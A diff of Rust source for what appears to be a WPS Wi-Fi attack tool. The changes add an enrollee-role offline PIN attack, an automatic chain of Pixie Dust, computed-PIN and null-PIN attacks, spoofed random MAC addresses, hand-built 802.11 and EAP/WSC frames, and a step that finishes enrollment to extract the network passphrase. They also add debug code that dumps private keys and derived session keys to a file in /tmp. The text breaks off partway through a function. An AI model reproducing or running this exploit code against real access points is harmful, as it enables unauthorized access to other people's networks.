@@ -58,6 +58,8 @@ pub enum WpsAttackType {
     NullPin,
     /// Computed PIN — try vendor-specific PIN generation algorithms.
     ComputedPin,
+    /// Enrollee-role offline PIN attack (AP Registrar, R-Hash1/R-Hash2).
+    OfflinePin,
     /// Auto — smart chain: ComputedPin → PixieDust → NullPin.
     Auto,
 }
@@ -69,6 +71,7 @@ impl WpsAttackType {
             Self::BruteForce => "Brute Force",
             Self::NullPin => "Null PIN",
             Self::ComputedPin => "Computed PIN",
+            Self::OfflinePin => "Enrollee Offline PIN",
             Self::Auto => "Auto",
         }
     }
@@ -79,6 +82,7 @@ impl WpsAttackType {
             Self::BruteForce => "brute",
             Self::NullPin => "null-pin",
             Self::ComputedPin => "pins",
+            Self::OfflinePin => "enrollee",
             Self::Auto => "auto",
         }
     }
@@ -104,6 +108,8 @@ pub struct WpsParams {
     // === Attack type ===
     /// Which WPS attack to run.
     pub attack_type: WpsAttackType,
+    /// Explicit single PIN to test end-to-end (overrides attack_type when set).
+    pub single_pin: Option<String>,
 
     // === Timing ===
     /// Timeout waiting for each EAP message from AP. Default: 5000ms.
@@ -155,6 +161,7 @@ impl Default for WpsParams {
     fn default() -> Self {
         Self {
             attack_type: WpsAttackType::PixieDust,
+            single_pin: None,
             eap_timeout: Duration::from_millis(5000),
             delay_between_attempts: Duration::from_millis(1500),
             lockout_delay: Duration::from_secs(60),
@@ -297,6 +304,7 @@ pub enum WpsStatus {
     /// Pixie Dust data collected but couldn't crack offline.
     /// Data can be exported for external pixiewps tool.
     PixieDataOnly,
+    PinFoundNoPsk,
     /// PIN wrong (brute force exhausted or single attempt failed).
     PinWrong,
     /// AP locked out (too many attempts).
@@ -436,6 +444,7 @@ pub struct WpsResult {
     pub device_name: String,
     /// Highest WPS phase reached before completion/failure.
     pub max_phase: WpsPhase,
+    pub detail: String,
 }
 
 /// Aggregate result after all targets have been processed.
@@ -745,6 +754,14 @@ impl WpsSession {
             enrollee_mac,
             &self.r_nonce,
         ) {
+            {
+                use std::io::Write;
+                if let Ok(mut f) = std::fs::OpenOptions::new().create(true).append(true).open("/tmp/wps_crypto_debug.txt") {
+                    let hexs = |b: &[u8]| b.iter().map(|x| format!("{:02x}", x)).collect::<String>();
+                    let _ = writeln!(f, "PRIV={}\nPKR={}\nPKE={}\nENONCE={}\nRNONCE={}\nMAC={}\nSHARED={}\nAUTHKEY={}\nKEYWRAP={}",
+                        hexs(&self.privkey), hexs(&self.pubkey), hexs(&self.pke), hexs(&self.e_nonce), hexs(&self.r_nonce), hexs(enrollee_mac), hexs(&shared), hexs(&keys.auth_key), hexs(&keys.key_wrap_key));
+                }
+            }
             self.authkey = keys.auth_key;
             self.keywrapkey = keys.key_wrap_key;
             self.emsk = keys.emsk;
@@ -921,6 +938,13 @@ impl WpsSession {
             return false;
         }
 
+        {
+            use std::io::Write;
+            if let Ok(mut f) = std::fs::OpenOptions::new().create(true).append(true).open("/tmp/wps_crypto_debug.txt") {
+                let hexs = |b: &[u8]| b.iter().map(|x| format!("{:02x}", x)).collect::<String>();
+                let _ = writeln!(f, "M3BODY={}\nEHASH1={}\nEHASH2={}", hexs(wps_body), hexs(&self.e_hash1), hexs(&self.e_hash2));
+            }
+        }
         self.last_msg_body = wps_body.to_vec();
         true
     }
@@ -1129,6 +1153,7 @@ fn run_wps_multi(
     for (idx, target) in targets.iter().enumerate() {
         if !running.load(Ordering::SeqCst) { break; }
         skip_target.store(false, Ordering::SeqCst); // reset per target
+        skip_attack.store(false, Ordering::SeqCst);
 
         // Inter-target delay (skip first)
         if idx > 0 && params.inter_target_delay > Duration::ZERO {
@@ -1206,6 +1231,7 @@ fn run_wps_multi(
             model: result_info.ap_model_name.clone(),
             device_name: result_info.ap_device_name.clone(),
             max_phase: result_info.phase,
+            detail: result_info.detail.clone(),
         };
 
         let is_success = result.status == WpsStatus::Success;
@@ -1273,6 +1299,13 @@ fn run_wps_multi(
 //  Single-target attack — DH keygen + exchange dispatch
 // ═══════════════════════════════════════════════════════════════════════════════
 
+fn random_local_mac() -> MacAddress {
+    let mut b = [0u8; 6];
+    let _ = getrandom::getrandom(&mut b);
+    b[0] = (b[0] & 0xFE) | 0x02;
+    MacAddress::new(b)
+}
+
 fn run_wps_attack_single(
     shared: &SharedAdapter,
     reader: &crate::pipeline::PipelineSubscriber,
@@ -1320,7 +1353,7 @@ fn run_wps_attack_single(
     let keygen_start = Instant::now();
 
     let use_fast_dh = matches!(params.attack_type,
-        WpsAttackType::ComputedPin | WpsAttackType::Auto | WpsAttackType::BruteForce);
+        WpsAttackType::ComputedPin | WpsAttackType::Auto | WpsAttackType::BruteForce | WpsAttackType::OfflinePin);
     let dh_result = if use_fast_dh {
         wps_dh_generate_fast()
     } else {
@@ -1355,17 +1388,24 @@ fn run_wps_attack_single(
     let is_success = || matches!(info.lock().unwrap_or_else(|e| e.into_inner()).status, WpsStatus::Success);
 
     // Dispatch based on attack type
+    if let Some(pin) = params.single_pin.clone() {
+        run_single_pin(shared, reader, bssid, &target.ssid, params, &mut session, info, events, running, start, &tx_opts,
+            &pin, target.capability, &target.supported_rates, attack_id);
+        shared.unlock_channel();
+        return;
+    }
     match params.attack_type {
         WpsAttackType::PixieDust => {
             run_pixie_dust(shared, reader, bssid, &target.ssid, params, &mut session, info, events, running, start, &tx_opts,
                 target.capability, &target.supported_rates, attack_id);
 
-            // After Pixie Dust, also try Null PIN if we reached M3 (AP is responsive)
             let status = info.lock().unwrap_or_else(|e| e.into_inner()).status;
-            if matches!(status, WpsStatus::PixieDataOnly) && running.load(Ordering::SeqCst) {
-                run_null_pin(shared, reader, bssid, &target.ssid, params, &mut session, info, events, running, start, &tx_opts,
-                    target.capability, &target.supported_rates, attack_id);
+            if !matches!(status, WpsStatus::Success) && running.load(Ordering::SeqCst) {
+                run_enrollee_offline(shared, reader, bssid, &target.ssid, params, info, events, running, start, &tx_opts, target.capability, &target.supported_rates, attack_id);
             }
+        }
+        WpsAttackType::OfflinePin => {
+            run_enrollee_offline(shared, reader, bssid, &target.ssid, params, info, events, running, start, &tx_opts, target.capability, &target.supported_rates, attack_id);
         }
         WpsAttackType::BruteForce => {
             run_brute_force(shared, reader, bssid, &target.ssid, params, &mut session, info, events, running, start, &tx_opts,
@@ -1380,14 +1420,9 @@ fn run_wps_attack_single(
                 target.capability, &target.supported_rates, &None, attack_id);
         }
         WpsAttackType::Auto => {
-            // Smart chain: ComputedPin → PixieDust → NullPin
-            // Each step checks skip_attack + running + success before continuing.
-            // Sub-attack tracking: push to info.sub_attacks for live view rendering.
-
-            // Clear sub-attacks for this target
+            // Unattended smart chain: Enrollee Offline PIN → Pixie Dust → Computed PINs → Null PIN.
             { info.lock().unwrap_or_else(|e| e.into_inner()).sub_attacks.clear(); }
 
-            // Helper: record a sub-attack start/end
             let push_sub = |info: &Arc<Mutex<WpsInfo>>, name: &str, active: bool| {
                 let mut i = info.lock().unwrap_or_else(|e| e.into_inner());
                 i.sub_attacks.push(SubAttackInfo {
@@ -1408,32 +1443,29 @@ fn run_wps_attack_single(
                 }
             };
 
-            // 1. Computed PINs
-            skip_attack.store(false, Ordering::SeqCst);
-            push_sub(info, "Computed PINs", true);
-            let sub_start = Instant::now();
-            run_computed_pins(shared, reader, bssid, &target.ssid, params, &mut session, info, events, running, start, &tx_opts,
-                target.capability, &target.supported_rates, &None, attack_id);
-            let sub_elapsed = sub_start.elapsed();
-
-            let cur_status = info.lock().unwrap_or_else(|e| e.into_inner()).status;
-            if skip_attack.load(Ordering::SeqCst) {
-                finish_sub(info, WpsStatus::Stopped, "skipped", sub_elapsed);
-                push_event(shared, events, start, WpsEventKind::AttackSkipped { attack_type: "Computed PIN".to_string() }, attack_id);
-            } else if matches!(cur_status, WpsStatus::Success) {
-                finish_sub(info, WpsStatus::Success, "PIN matched!", sub_elapsed);
-            } else {
-                let detail = {
+            // 1. Enrollee-role offline PIN attack (AP Registrar: R-Hash1/R-Hash2 recovery).
+            if should_continue() {
+                skip_attack.store(false, Ordering::SeqCst);
+                push_sub(info, "Enrollee Offline PIN", true);
+                let sub_start = Instant::now();
+                run_enrollee_offline(shared, reader, bssid, &target.ssid, params, info, events, running, start, &tx_opts,
+                    target.capability, &target.supported_rates, attack_id);
+                let sub_elapsed = sub_start.elapsed();
+                let (cur_status, detail) = {
                     let i = info.lock().unwrap_or_else(|e| e.into_inner());
-                    if i.pin_found.is_some() { "found".to_string() }
-                    else { "no candidates".to_string() }
+                    (i.status, i.detail.clone())
                 };
-                // Use real status — might be AuthFailed, not just PinWrong
-                let sub_status = if detail == "no candidates" { WpsStatus::PinWrong } else { cur_status };
-                finish_sub(info, sub_status, &detail, sub_elapsed);
+                if matches!(cur_status, WpsStatus::Success) {
+                    finish_sub(info, WpsStatus::Success, "PIN recovered offline", sub_elapsed);
+                } else if matches!(cur_status, WpsStatus::Locked) {
+                    finish_sub(info, WpsStatus::Locked, &detail, sub_elapsed);
+                    skip_attack.store(true, Ordering::SeqCst);
+                } else {
+                    finish_sub(info, cur_status, &detail, sub_elapsed);
+                }
             }
 
-            // 2. Pixie Dust
+            // 2. Pixie Dust (Registrar-role capture).
             if !is_success() && should_continue() {
                 skip_attack.store(false, Ordering::SeqCst);
                 push_sub(info, "Pixie Dust", true);
@@ -1441,12 +1473,8 @@ fn run_wps_attack_single(
                 run_pixie_dust(shared, reader, bssid, &target.ssid, params, &mut session, info, events, running, start, &tx_opts,
                     target.capability, &target.supported_rates, attack_id);
                 let sub_elapsed = sub_start.elapsed();
-
                 let cur_status = info.lock().unwrap_or_else(|e| e.into_inner()).status;
-                if skip_attack.load(Ordering::SeqCst) {
-                    finish_sub(info, WpsStatus::Stopped, "skipped", sub_elapsed);
-                    push_event(shared, events, start, WpsEventKind::AttackSkipped { attack_type: "Pixie Dust".to_string() }, attack_id);
-                } else if matches!(cur_status, WpsStatus::Success) {
+                if matches!(cur_status, WpsStatus::Success) {
                     finish_sub(info, WpsStatus::Success, "PIN cracked!", sub_elapsed);
                 } else {
                     let phase = info.lock().unwrap_or_else(|e| e.into_inner()).phase;
@@ -1459,7 +1487,27 @@ fn run_wps_attack_single(
                 }
             }
 
-            // 3. Null PIN
+            // 3. Computed PINs.
+            if !is_success() && should_continue() {
+                skip_attack.store(false, Ordering::SeqCst);
+                push_sub(info, "Computed PINs", true);
+                let sub_start = Instant::now();
+                run_computed_pins(shared, reader, bssid, &target.ssid, params, &mut session, info, events, running, start, &tx_opts,
+                    target.capability, &target.supported_rates, &None, attack_id);
+                let sub_elapsed = sub_start.elapsed();
+                let cur_status = info.lock().unwrap_or_else(|e| e.into_inner()).status;
+                if matches!(cur_status, WpsStatus::Success) {
+                    finish_sub(info, WpsStatus::Success, "PIN matched!", sub_elapsed);
+                } else {
+                    let detail = {
+                        let i = info.lock().unwrap_or_else(|e| e.into_inner());
+                        if i.pin_found.is_some() { "found".to_string() } else { "no candidates".to_string() }
+                    };
+                    finish_sub(info, cur_status, &detail, sub_elapsed);
+                }
+            }
+
+            // 4. Null PIN.
             if !is_success() && should_continue() {
                 skip_attack.store(false, Ordering::SeqCst);
                 push_sub(info, "Null PIN", true);
@@ -1467,17 +1515,11 @@ fn run_wps_attack_single(
                 run_null_pin(shared, reader, bssid, &target.ssid, params, &mut session, info, events, running, start, &tx_opts,
                     target.capability, &target.supported_rates, attack_id);
                 let sub_elapsed = sub_start.elapsed();
-
                 let cur_status = info.lock().unwrap_or_else(|e| e.into_inner()).status;
+                let detail = info.lock().unwrap_or_else(|e| e.into_inner()).detail.clone();
                 if matches!(cur_status, WpsStatus::Success) {
                     finish_sub(info, WpsStatus::Success, "PIN accepted!", sub_elapsed);
                 } else {
-                    let phase = info.lock().unwrap_or_else(|e| e.into_inner()).phase;
-                    let detail = match phase {
-                        WpsPhase::Done => "rejected".to_string(),
-                        _ => format!("timeout at {}", phase.short_label()),
-                    };
-                    // Use the real status from the exchange, not a generic PinWrong
                     finish_sub(info, cur_status, &detail, sub_elapsed);
                 }
             }
@@ -1539,9 +1581,29 @@ fn run_pixie_dust(
                     elapsed_ms: crack_start.elapsed().as_millis() as u64,
                 }, attack_id);
                 let _ = mode; // mode already logged via PixiePrngRecovered event
-                set_status(info, WpsStatus::Success);
                 let mut i = info.lock().unwrap_or_else(|e| e.into_inner());
-                i.pin_found = Some(pin);
+                i.pin_found = Some(pin.clone());
+                drop(i);
+                // Finish the WPS enrollment with the recovered PIN to obtain the actual PSK.
+                send_nack(shared, session, &bssid, tx_opts, info, events, start);
+                send_disassoc(shared, bssid, tx_opts, info, events, start, attack_id);
+                thread::sleep(Duration::from_millis(300));
+                session.reset_for_new_attempt();
+                session.pin = pin.clone();
+                set_status(info, WpsStatus::InProgress);
+                let result = wps_single_exchange(
+                    shared, reader, bssid, ssid, params, session, info, events, running, start,
+                    tx_opts, 2, ap_capability, ap_rates, attack_id,
+                );
+                if let ExchangeResult::PinCorrect { psk } = result {
+                    set_status(info, WpsStatus::Success);
+                    let mut i = info.lock().unwrap_or_else(|e| e.into_inner());
+                    i.pin_found = Some(pin.clone());
+                    i.psk_found = Some(psk.clone());
+                    push_event(shared, events, start, WpsEventKind::PinSuccess { pin, psk }, attack_id);
+                } else {
+                    set_status(info, WpsStatus::PinFoundNoPsk);
+                }
             } else {
                 push_event(shared, events, start, WpsEventKind::PixieCrackFailed, attack_id);
                 set_status(info, WpsStatus::PixieDataOnly);
@@ -1562,9 +1624,724 @@ fn run_pixie_dust(
     send_disassoc(shared, bssid, tx_opts, info, events, start, attack_id);
 }
 
+
+// ═══════════════════════════════════════════════════════════════════════════════
+//  Enrollee-role offline PIN attack (AP as Registrar)
+// ═══════════════════════════════════════════════════════════════════════════════
+
+struct EnrolleeCtx {
+    our_mac: MacAddress,
+    privkey: Vec<u8>,
+    pubkey: Vec<u8>,
+    e_nonce: [u8; 16],
+    r_nonce: [u8; 16],
+    uuid_e: [u8; 16],
+    ap_pub: Vec<u8>,
+    eap_id: u8,
+    authkey: [u8; 32],
+    keywrapkey: [u8; 16],
+    last_body: Vec<u8>,
+}
+
+impl EnrolleeCtx {
+    fn new(our_mac: MacAddress) -> Option<Self> {
+        let (privkey, pubkey) = wps_dh_generate_fast()?;
+        let mut e_nonce = [0u8; 16];
+        let mut uuid_e = [0u8; 16];
+        getrandom::getrandom(&mut e_nonce).ok()?;
+        getrandom::getrandom(&mut uuid_e).ok()?;
+        if let Ok(hex) = std::env::var("ATLAS_UUID_E") {
+            if hex.len() == 32 {
+                let mut parsed = [0u8; 16];
+                let mut ok = true;
+                for i in 0..16 {
+                    match u8::from_str_radix(&hex[i*2..i*2+2], 16) { Ok(v) => parsed[i] = v, Err(_) => { ok = false; break; } }
+                }
+                if ok { uuid_e = parsed; }
+            }
+        }
+        Some(Self {
+            our_mac,
+            privkey,
+            pubkey,
+            e_nonce,
+            r_nonce: [0u8; 16],
+            uuid_e,
+            ap_pub: Vec::new(),
+            eap_id: 0,
+            authkey: [0u8; 32],
+            keywrapkey: [0u8; 16],
+            last_body: Vec::new(),
+        })
+    }
+}
+
+fn build_enrollee_eap_identity_response(id: u8) -> Vec<u8> {
+    let identity = b"WFA-SimpleConfig-Enrollee-1-0";
+    let eap_len = 5 + identity.len();
+    let mut eap = Vec::with_capacity(eap_len);
+    eap.push(2);
+    eap.push(id);
+    eap.extend_from_slice(&(eap_len as u16).to_be_bytes());
+    eap.push(1);
+    eap.extend_from_slice(identity);
+    eap
+}
+
+fn build_wps_assoc_ie_enrollee() -> Vec<u8> {
+    fn tlv(t: u16, v: &[u8]) -> Vec<u8> {
+        let mut out = Vec::with_capacity(4 + v.len());
+        out.extend_from_slice(&t.to_be_bytes());
+        out.extend_from_slice(&(v.len() as u16).to_be_bytes());
+        out.extend_from_slice(v);
+        out
+    }
+    let mut body = Vec::new();
+    body.extend(tlv(0x104A, &[0x10]));
+    body.extend(tlv(0x1008, &0x008cu16.to_be_bytes()));
+    body.extend(tlv(0x100E, &0u16.to_be_bytes()));
+    body.extend(tlv(0x103C, &[0x01]));
+    body.extend(tlv(0x1049, &[0x00, 0x06, 0x00, 0x37, 0x2A, 0x00, 0x01, 0x20]));
+    let mut ie = Vec::with_capacity(2 + 4 + body.len());
+    ie.push(221);
+    ie.push((4 + body.len()) as u8);
+    ie.extend_from_slice(&[0x00, 0x50, 0xF2, 0x04]);
+    ie.extend_from_slice(&body);
+    ie
+}
+
+fn wps_body_auth_offsets(body: &[u8]) -> Option<(usize, usize)> {
+    let mut off = 0usize;
+    while off + 4 <= body.len() {
+        let t = u16::from_be_bytes([body[off], body[off + 1]]);
+        let l = u16::from_be_bytes([body[off + 2], body[off + 3]]) as usize;
+        if off + 4 + l > body.len() { break; }
+        if t == attr::AUTHENTICATOR && l == 8 {
+            return Some((off, off + 4));
+        }
+        off += 4 + l;
+    }
+    None
+}
+
+fn patch_enrollee_auth(ctx: &EnrolleeCtx, body: &mut [u8], prev: &[u8]) -> bool {
+    let Some((tlv_off, val_off)) = wps_body_auth_offsets(body) else { return false; };
+    let Some(auth) = compute_wps_authenticator(&ctx.authkey, prev, &body[..tlv_off]) else { return false; };
+    patch_authenticator_at(body, val_off, &auth);
+    true
+}
+
+fn verify_enrollee_auth(ctx: &EnrolleeCtx, body: &[u8], prev: &[u8]) -> bool {
+    let Some((tlv_off, val_off)) = wps_body_auth_offsets(body) else { return true; };
+    let Some(expected) = compute_wps_authenticator(&ctx.authkey, prev, &body[..tlv_off]) else { return false; };
+    body.len() >= val_off + 8 && &body[val_off..val_off + 8] == &expected[..]
+}
+
+fn enrollee_connect(
+    shared: &SharedAdapter,
+    reader: &crate::pipeline::PipelineSubscriber,
+    bssid: MacAddress,
+    ssid: &str,
+    ctx: &mut EnrolleeCtx,
+    params: &WpsParams,
+    running: &Arc<AtomicBool>,
+    tx_opts: &TxOptions,
+    info: &Arc<Mutex<WpsInfo>>,
+    ap_capability: u16,
+    ap_rates: &[u8],
+    attack_id: AttackId,
+) -> bool {
+    let mut auth_ok = false;
+    for attempt in 0..=params.auth_retries {
+        if !running.load(Ordering::SeqCst) { return false; }
+        if attempt > 0 { thread::sleep(params.auth_retry_delay); }
+        let auth_frame = frames::build_auth(
+            &ctx.our_mac, &bssid, ieee80211::auth_algo::OPEN_SYSTEM, 1, StatusCode::Success,
+        );
+        tx_frame_repeat(shared, &auth_frame, tx_opts, 3);
+        inc_frames_sent(info);
+        if let Some(resp) = wait_for_mgmt(reader, &bssid, ieee80211::frame_subtype::AUTH, params.eap_timeout, running) {
+            inc_frames_received(info);
+            if let Some((_hdr, body)) = frames::parse_auth(&resp) {
+                if body.status == 0 && body.seq == 2 { auth_ok = true; break; }
+            }
+        }
+    }
+    if !auth_ok { eprintln!("[enrollee] auth failed (no response/status)"); return false; }
+    eprintln!("[enrollee] auth ok");
+
+    let wps_ie = build_wps_assoc_ie_enrollee();
+    let mut assoc_ok = false;
+    for attempt in 0..=params.assoc_retries {
+        if !running.load(Ordering::SeqCst) { return false; }
+        if attempt > 0 { thread::sleep(params.auth_retry_delay); }
+        let mut ies = Vec::with_capacity(256);
+        let ssid_bytes = ssid.as_bytes();
+        let ssid_len = ssid_bytes.len().min(32) as u8;
+        ies.push(0x00); ies.push(ssid_len);
+        ies.extend_from_slice(&ssid_bytes[..ssid_len as usize]);
+        let exact = std::env::var("ATLAS_ASSOC_EXACT").is_ok();
+        let basic_rates: Vec<u8> = if exact {
+            vec![0x02, 0x04, 0x0b, 0x16, 0x0c, 0x12, 0x18, 0x24]
+        } else if ap_rates.is_empty() {
+            vec![0x82, 0x84, 0x8B, 0x96, 0x0C, 0x12, 0x18, 0x24]
+        } else { ap_rates.iter().take(8).copied().collect() };
+        ies.push(0x01); ies.push(basic_rates.len() as u8);
+        ies.extend_from_slice(&basic_rates);
+        if !exact && ap_rates.len() > 8 {
+            let ext: Vec<u8> = ap_rates.iter().skip(8).copied().collect();
+            ies.push(50); ies.push(ext.len() as u8);
+            ies.extend_from_slice(&ext);
+        }
+        ies.extend_from_slice(&wps_ie);
+        let assoc_caps = if exact { 0x0431 } else { ap_capability & !0x0010 };
+        let listen = if exact { 3 } else { 10 };
+        if let Some(assoc_frame) = frames::build_assoc_request(&ctx.our_mac, &bssid, assoc_caps, listen, &ies) {
+            tx_frame_repeat(shared, &assoc_frame, tx_opts, 3);
+            inc_frames_sent(info);
+        }
+        if let Some(resp) = wait_for_mgmt(reader, &bssid, ieee80211::frame_subtype::ASSOC_RESP, params.eap_timeout, running) {
+            inc_frames_received(info);
+            if let Some((_hdr, body)) = frames::parse_assoc_response(&resp) {
+                eprintln!("[enrollee] assoc resp status={}", body.status);
+                if body.status == 0 { assoc_ok = true; break; }
+            }
+        } else {
+            eprintln!("[enrollee] assoc no response attempt {}", attempt);
+        }
+    }
+    if !assoc_ok { eprintln!("[enrollee] assoc failed"); return false; }
+    eprintln!("[enrollee] assoc ok");
+    if std::env::var("ATLAS_WPS_FUZZ_RAW").is_ok() {
+        wpsplinter_check(shared, reader, bssid, ctx, running, tx_opts, info);
+        return false;
+    }
+    thread::sleep(Duration::from_millis(300));
+
+    reader.drain();
+    let eapol_start = build_eapol_start_frame(&bssid, &ctx.our_mac);
+    tx_frame_repeat(shared, &eapol_start, tx_opts, 3);
+    inc_frames_sent(info);
+
+    let mut deadline = Instant::now() + params.eap_timeout * 4;
+    let mut identity_responses = 0u32;
+    let mut last_identity_sent: Option<Instant> = None;
+    let mut last_identity_id: Option<u8> = None;
+    let mut first_identity_at: Option<Instant> = None;
+    while Instant::now() < deadline && running.load(Ordering::SeqCst) {
+        let now = Instant::now();
+        if std::env::var("ATLAS_WPSPLINTER_CHECK").is_ok() {
+            if let Some(fi) = first_identity_at {
+                if now >= fi + Duration::from_millis(700) { return true; }
+            }
+        }
+        let wait = if let Some(ls) = last_identity_sent {
+            let until_resend = (ls + Duration::from_millis(800)).saturating_duration_since(now);
+            until_resend.max(Duration::from_millis(20)).min(Duration::from_millis(200))
+        } else {
+            deadline.saturating_duration_since(now).min(params.eap_timeout)
+        };
+        let Some(eap_data) = wait_for_eap(reader, &bssid, wait, running) else {
+            let now = Instant::now();
+            if let Some(ls) = last_identity_sent {
+                if now >= ls + Duration::from_millis(800) {
+                    if identity_responses > 10 { return false; }
+                    let identity_resp = build_enrollee_eap_identity_response(ctx.eap_id);
+                    let data_frame = build_data_frame(&bssid, &ctx.our_mac, &identity_resp);
+                    tx_frame_repeat(shared, &data_frame, tx_opts, 1);
+                    inc_frames_sent(info);
+                    identity_responses += 1;
+                    last_identity_sent = Some(now);
+                    last_identity_id = Some(ctx.eap_id);
+                }
+            } else {
+                tx_frame_repeat(shared, &eapol_start, tx_opts, 2);
+                inc_frames_sent(info);
+            }
+            continue;
+        };
+        inc_frames_received(info);
+        if eap_data.len() < 2 { continue; }
+        ctx.eap_id = eap_data[1];
+        if eap_data[0] == 4 { return false; }
+        if let Some(wsc) = parse_eap_wsc(&eap_data) {
+            if wsc.op_code == opcode::WSC_START {
+                ctx.eap_id = wsc.id;
+                return true;
+            }
+            if wsc.op_code == opcode::WSC_NACK {
+                return false;
+            }
+        }
+        if eap_data[0] == 1 && eap_data.len() >= 5 && eap_data[4] == 1 {
+            let now = Instant::now();
+            let should_send = match last_identity_sent {
+                None => true,
+                Some(ls) => now >= ls + Duration::from_millis(250) || last_identity_id != Some(ctx.eap_id),
+            };
+            if should_send {
+                if identity_responses == 0 {
+                    eprintln!("[enrollee] AP IdReq id={} raw_head={:02x?}", ctx.eap_id, &eap_data[..eap_data.len().min(40)]);
+                }
+                identity_responses += 1;
+                if identity_responses == 1 { first_identity_at = Some(now); }
+                if identity_responses > 10 { return false; }
+                let identity_resp = build_enrollee_eap_identity_response(ctx.eap_id);
+                let data_frame = build_data_frame(&bssid, &ctx.our_mac, &identity_resp);
+                tx_frame_repeat(shared, &data_frame, tx_opts, 1);
+                inc_frames_sent(info);
+                last_identity_sent = Some(now);
+                last_identity_id = Some(ctx.eap_id);
+                if identity_responses == 1 {
+                    deadline = Instant::now() + params.eap_timeout * 3;
+                }
+            }
+        }
+    }
+    if identity_responses > 0 {
+        set_status(info, WpsStatus::Locked);
+        set_detail(info, "WPS locked or Enrollee role rejected (no WSC_Start)");
+    } else {
+        set_status(info, WpsStatus::Locked);
+        set_detail(info, "WPS locked or silent (no EAP response)");
+    }
+    false
+}
+
+fn enrollee_send_and_wait(
+    shared: &SharedAdapter,
+    reader: &crate::pipeline::PipelineSubscriber,
+    bssid: MacAddress,
+    ctx: &mut EnrolleeCtx,
+    body: &[u8],
+    expected: WpsMessageType,
+    params: &WpsParams,
+    running: &Arc<AtomicBool>,
+    tx_opts: &TxOptions,
+    info: &Arc<Mutex<WpsInfo>>,
+) -> Option<WpsMessage> {
+    let eap = build_eap_wsc_msg(ctx.eap_id, opcode::WSC_MSG, body);
+    let frame = build_data_frame(&bssid, &ctx.our_mac, &eap);
+    eprintln!("[enrollee] send expected={:?} eap_id={} frame_len={} body_len={} body_head={:02x?}", expected, ctx.eap_id, frame.len(), body.len(), &body[..body.len().min(40)]);
+    reader.drain();
+    let txres = shared.tx_frame(&frame, tx_opts);
+    eprintln!("[enrollee] tx result={:?}", txres);
+    tx_frame_repeat(shared, &frame, tx_opts, 2);
+    inc_frames_sent(info);
+    let deadline = Instant::now() + params.eap_timeout * 3;
+    let mut start_resends = 0u32;
+    while Instant::now() < deadline && running.load(Ordering::SeqCst) {
+        let remaining = deadline.saturating_duration_since(Instant::now());
+        let wait = remaining.min(params.eap_timeout);
+        let Some(eap_data) = wait_for_eap(reader, &bssid, wait, running) else { continue; };
+        inc_frames_received(info);
+        if eap_data.len() < 2 { continue; }
+        ctx.eap_id = eap_data[1];
+        if eap_data[0] == 4 { return None; }
+        if let Some(wsc) = parse_eap_wsc(&eap_data) {
+            if wsc.op_code == opcode::WSC_START {
+                start_resends += 1;
+                if start_resends <= 2 {
+                    tx_frame_repeat(shared, &frame, tx_opts, 2);
+                    inc_frames_sent(info);
+                }
+                continue;
+            }
+            if wsc.op_code == opcode::WSC_NACK {
+                return None;
+            }
+            if wsc.op_code != opcode::WSC_MSG { continue; }
+            let Some(msg) = parse_wps_message(wsc.body) else { eprintln!("[enrollee] WSC op={} parse_msg failed len={}", wsc.op_code, eap_data.len()); continue; };
+            let cm = tlv_find(wsc.body, attr::CONFIG_METHODS).and_then(|v| if v.len() == 2 { Some(u16::from_be_bytes([v[0], v[1]])) } else { None });
+            let dpw = tlv_find(wsc.body, attr::DEVICE_PASSWORD_ID).and_then(|v| if v.len() == 2 { Some(u16::from_be_bytes([v[0], v[1]])) } else { None });
+            eprintln!("[enrollee] WSC op={} id={} msg_type={:?} len={} err={:?} cfg_methods={:x?} dev_pw={:x?}", wsc.op_code, wsc.id, msg.msg_type, eap_data.len(), msg.config_error, cm, dpw);
+            if msg.msg_type == WpsMessageType::M2D {
+                let cm = tlv_find(wsc.body, attr::CONFIG_METHODS).and_then(|v| if v.len() == 2 { Some(u16::from_be_bytes([v[0], v[1]])) } else { None });
+                let err = msg.config_error.unwrap_or(0);
+                if err == 15 || err == 0x0f00 || err == 3840 {
+                    set_status(info, WpsStatus::Locked);
+                    set_detail(info, "WPS setup locked (M2D config_error=15)");
+                    eprintln!("[enrollee] WPS setup locked (M2D err=15)");
+                    return None;
+                }
+                if let Some(cm) = cm {
+                    if cm & (0x0004 | 0x0008 | 0x0100) == 0 {
+                        set_status(info, WpsStatus::Locked);
+                        set_detail(info, &format!("WPS PIN not enabled (M2D err={} config_methods={:04x} PBC-only)", err, cm));
+                        eprintln!("[enrollee] WPS PIN not enabled (M2D err={} cfg={:04x})", err, cm);
+                        return None;
+                    }
+                }
+                if let Some(rn) = msg.registrar_nonce {
+                    ctx.r_nonce = rn;
+                }
+                let ack_body = build_wsc_ack(&ctx.e_nonce, &ctx.r_nonce);
+                let mut ack_id = wsc.id;
+                if std::env::var("ATLAS_ACK_IDPLUS1").is_ok() { ack_id = ack_id.wrapping_add(1); }
+                let ack_eap = build_eap_wsc_msg(ack_id, opcode::WSC_ACK, &ack_body);
+                let ack_frame = build_data_frame(&bssid, &ctx.our_mac, &ack_eap);
+                eprintln!("[enrollee] sending WSC_ACK id={} (req {}) len={} rnonce={:02x?} enonce_eq={} ack_body={:02x?}", ack_id, wsc.id, ack_frame.len(), &ctx.r_nonce[..4], msg.enrollee_nonce == Some(ctx.e_nonce), &ack_eap);
+                reader.drain();
+                tx_frame_repeat(shared, &ack_frame, tx_opts, 3);
+                inc_frames_sent(info);
+                if std::env::var("ATLAS_RESEND_M1_AFTER_ACK").is_ok() {
+                    ctx.eap_id = ctx.eap_id.wrapping_add(1);
+                    let again = build_eap_wsc_msg(ctx.eap_id, opcode::WSC_MSG, body);
+                    let again_frame = build_data_frame(&bssid, &ctx.our_mac, &again);
+                    tx_frame_repeat(shared, &again_frame, tx_opts, 1);
+                    inc_frames_sent(info);
+                }
+                continue;
+            }
+            if msg.msg_type == expected {
+                ctx.eap_id = wsc.id;
+                return Some(msg);
+            }
+            if msg.msg_type == expected_out_of_order_retransmit(expected) {
+                tx_frame_repeat(shared, &frame, tx_opts, 2);
+                inc_frames_sent(info);
+                continue;
+            }
+        }
+    }
+    None
+}
+
+fn expected_out_of_order_retransmit(_expected: WpsMessageType) -> WpsMessageType {
+    WpsMessageType::M1
+}
+
+fn enrollee_start_to_m4(
+    shared: &SharedAdapter,
+    reader: &crate::pipeline::PipelineSubscriber,
+    bssid: MacAddress,
+    ssid: &str,
+    our_mac: MacAddress,
+    ehash1: &[u8; 32],
+    ehash2: &[u8; 32],
+    params: &WpsParams,
+    running: &Arc<AtomicBool>,
+    tx_opts: &TxOptions,
+    info: &Arc<Mutex<WpsInfo>>,
+    ap_capability: u16,
